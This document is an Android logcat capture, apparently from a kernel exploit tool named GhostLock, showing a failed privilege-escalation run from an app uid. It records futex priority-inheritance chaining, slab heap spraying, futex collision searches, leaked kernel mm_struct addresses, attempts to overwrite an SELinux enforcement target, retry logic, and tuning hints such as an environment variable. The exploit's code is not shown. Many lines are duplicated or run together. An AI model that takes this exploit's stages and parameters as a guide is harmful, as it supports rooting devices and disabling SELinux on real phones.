+10-04 21:27:12.438  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.438  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.438  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.438  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.438  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.438  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.438  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.438  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.438  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.438  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.438  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.438  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.438  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.438  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.438  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.438  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.439  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.439  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.439  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.439  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.439  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.439  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.439  3198  3198 I GhostLock: PL|   [ckpt] t+300ms enforce=-1
+10-04 21:27:12.439  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.439  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.439  3198  3198 I GhostLock: PL| [*]   [ckpt] t+300ms enforce=-1
+10-04 21:27:12.439  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.439  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.439  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.439  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.439  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.439  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.439  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.439  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.439  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.439  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.439  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.439  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.439  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.439  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.439  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.439  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.439  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.439  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.439  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.439  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.439  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.439  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.439  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.439  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.439  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.439  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.439  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.439  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.440  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.440  3198  3198 I GhostLock: PL|   [ckpt] t+400ms enforce=-1
+10-04 21:27:12.440  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.440  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.440  3198  3198 I GhostLock: PL| [*]   [ckpt] t+400ms enforce=-1
+10-04 21:27:12.440  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.440  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.440  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.440  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.440  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.440  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.440  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.440  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.440  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.440  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.440  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.440  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.440  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.440  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.440  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.440  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.440  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.440  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.440  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.440  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.440  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.440  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.440  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.440  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.440  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.440  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.440  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.440  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.440  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.440  3198  3198 I GhostLock: PL|   [ckpt] t+500ms enforce=-1
+10-04 21:27:12.440  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.440  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.441  3198  3198 I GhostLock: PL| [*]   [ckpt] t+500ms enforce=-1
+10-04 21:27:12.441  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.441  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.441  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.441  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.441  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.441  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.441  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.441  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.441  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.441  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.441  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.441  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.441  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.441  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.441  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.441  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.441  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.441  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.441  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.441  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.441  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.441  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.441  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.441  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.441  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.441  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.441  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.441  3198  3198 I GhostLock: PL| [*] mcast route done=0 calls=0 success=0 step=55 errno=0
+10-04 21:27:12.441  3198  3198 I GhostLock: PL| mcast route done=0 calls=0 success=0 step=55 errno=0
+10-04 21:27:12.441  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.441  3198  3198 I GhostLock: PL| owner holding f_pi_target, chained on f_pi_chain ret=0 errno=0 cpu=0
+10-04 21:27:12.441  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.441  3198  3198 I GhostLock: PL| [*] owner holding f_pi_target, chained on f_pi_chain ret=0 errno=0 cpu=0
+10-04 21:27:12.442  3198  3198 I GhostLock: PL|   [ckpt] route_done step=55 err=0 calls=0 success=0
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| [*]   [ckpt] route_done step=55 err=0 calls=0 success=0
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| [T+6612ms]   PI route done
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| [*] [T+6612ms]   PI route done
+10-04 21:27:12.442  3198  3198 I GhostLock: PL|   self uid=10089 euid=10089 (post-route)
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.442  3198  3198 I GhostLock: PL|   PI route did not produce a verified write
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| W1: SELinux attempt 1 route failed; backing off
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| [-]   self uid=10089 euid=10089 (post-route)
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| [-]   PI route did not produce a verified write
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| [-] W1: SELinux attempt 1 route failed; backing off
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| W1: SELinux attempt 2/3
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| [*] W1: SELinux attempt 2/3
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| === W1: SELinux === target=0xffffff8002d240f8 mode=1 leaf=0
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| [T+6776ms]   heap spray start
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| [*] === W1: SELinux === target=0xffffff8002d240f8 mode=1 leaf=0
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| [*] [T+6776ms]   heap spray start
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +454ms
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| [spray] mm spray + kernelsnitch ready (cpu=4) +454ms
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| [*] [spray] finding futex collisions... +1081ms
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| [spray] finding futex collisions... +1081ms
+10-04 21:27:12.442  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| [*] [spray] early collision screen 13/3 at 37%
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| [spray] early collision screen 13/3 at 37%
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| [spray] futex collisions found +2292ms
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| [*] [spray] futex collisions found +2292ms
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| [spray] mm_struct leaked=0xffffff8043350c00 +2299ms
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| [spray] leaked=ffffff8043350c00 slab_base=ffffff8043350000 frag_order=2
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff8043350c00 +2299ms
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| [*] [spray] leaked=ffffff8043350c00 slab_base=ffffff8043350000 frag_order=2
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| [-] prepare_kernel_page retry 1/12 +2558msprepare_kernel_page retry 1/12 +2558ms
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +495ms
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| [spray] mm spray + kernelsnitch ready (cpu=4) +495ms
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| [*] [spray] finding futex collisions... +1109ms
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| [spray] finding futex collisions... +1109ms
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| [*] [spray] early collision screen 12/3 at 37%
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| [spray] early collision screen 12/3 at 37%
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| [spray] futex collisions found +2330ms
+10-04 21:27:12.443  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| [*] [spray] futex collisions found +2330ms
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| [spray] mm_struct leaked=0xffffff8043351400 +2339ms
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| [spray] leaked=ffffff8043351400 slab_base=ffffff8043350000 frag_order=2
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff8043351400 +2339ms
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| [*] [spray] leaked=ffffff8043351400 slab_base=ffffff8043350000 frag_order=2
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| [-] prepare_kernel_page retry 2/12 +5316ms
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| prepare_kernel_page retry 2/12 +5316ms
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +505ms
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| [spray] mm spray + kernelsnitch ready (cpu=4) +505ms
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| [*] [spray] finding futex collisions... +1135ms
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| [spray] finding futex collisions... +1135ms
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| [*] [spray] early collision screen 15/3 at 37%
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| [spray] early collision screen 15/3 at 37%
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| [spray] futex collisions found +2320ms
+10-04 21:27:12.444  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| [*] [spray] futex collisions found +2320ms
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| [spray] mm_struct leaked=0xffffff8067687000 +2382ms
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| [spray] leaked=ffffff8067687000 slab_base=ffffff8067684000 frag_order=2
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff8067687000 +2382ms
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| [*] [spray] leaked=ffffff8067687000 slab_base=ffffff8067684000 frag_order=2
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| [-] prepare_kernel_page retry 3/12 +8146ms
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| prepare_kernel_page retry 3/12 +8146ms
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +487ms
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| [spray] mm spray + kernelsnitch ready (cpu=4) +487ms
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| [*] [spray] finding futex collisions... +1126ms
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| [spray] finding futex collisions... +1126ms
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| [*] [spray] early collision screen 16/3 at 37%
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| [spray] early collision screen 16/3 at 37%
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| [spray] futex collisions found +2366ms
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| [*] [spray] futex collisions found +2366ms
+10-04 21:27:12.445  3198  3198 I GhostLock: PL| [spray] mm_struct leaked=0xffffff8008a04400 +2397ms
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| [spray] leaked=ffffff8008a04400 slab_base=ffffff8008a04000 frag_order=2
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff8008a04400 +2397ms
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| [*] [spray] leaked=ffffff8008a04400 slab_base=ffffff8008a04000 frag_order=2
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| [-] prepare_kernel_page retry 4/12 +10829msprepare_kernel_page retry 4/12 +10829ms
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)[spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +490ms
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| [spray] mm spray + kernelsnitch ready (cpu=4) +490ms
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| [*] [spray] finding futex collisions... +1072ms
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| [spray] finding futex collisions... +1072ms
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| [*] [spray] early collision screen 9/3 at 37%
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| [spray] early collision screen 9/3 at 37%
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| [spray] futex collisions found +2259ms
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| [*] [spray] futex collisions found +2259ms
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| [spray] mm_struct leaked=0xffffff8041927000 +2265ms
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.446  3198  3198 I GhostLock: PL| [spray] leaked=ffffff8041927000 slab_base=ffffff8041924000 frag_order=2
